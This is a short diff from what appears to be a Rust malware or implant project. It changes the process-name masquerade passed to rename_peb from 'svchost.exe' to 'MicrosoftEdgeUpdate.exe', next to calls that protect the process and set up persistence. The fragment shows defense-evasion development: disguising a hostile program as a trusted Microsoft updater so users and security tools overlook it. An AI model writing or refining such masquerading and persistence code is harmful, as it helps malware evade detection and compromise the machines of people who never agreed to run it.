@@ -63,7 +63,7 @@ fn main() {
     }
 
     let _ = core::defense::protect_process();
-    core::defense::rename_peb("svchost.exe");
+    core::defense::rename_peb("MicrosoftEdgeUpdate.exe");
 
     features::persist::setup_persistence(&persist_name);
 
